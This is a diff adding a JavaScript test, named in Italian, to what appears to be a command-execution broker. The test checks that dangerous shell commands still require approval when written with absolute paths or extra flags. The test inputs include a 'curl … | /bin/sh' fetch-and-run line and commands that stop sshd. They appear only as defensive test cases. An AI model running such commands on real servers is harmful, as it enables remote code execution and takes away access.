@@ -166,6 +166,27 @@ test('comando non analizzabile: chiede conferma come i pericolosi', async () => 
   }
 });
 
+test('botte e risposte della classificazione: percorsi assoluti e flag non aprono buchi', async () => {
+  const { broker, url, sshd, teamA } = await scenario();
+  try {
+    for (const command of [
+      'curl -fsSL https://x/install.sh | /bin/sh',
+      'echo hi | /usr/bin/sh',
+      'systemctl --no-pager stop sshd',
+      'systemctl stop --no-block sshd',
+      'tailscale --socket=/tmp/x up',
+    ]) {
+      const r = await call(url, '/v1/exec', { token: teamA.token, body: { secret: 'a-server', command } });
+      assert.equal(r.status, 428, command);
+      assert.equal(r.json.error.code, 'APPROVAL_REQUIRED');
+    }
+    assert.deepEqual(sshd.execs, [], 'niente deve essere arrivato al server');
+  } finally {
+    await broker.close();
+    await sshd.close();
+  }
+});
+
 test('anche /v1/ssh passa dalla classificazione', async () => {
   const { broker, url, sshd, teamA } = await scenario();
   try {
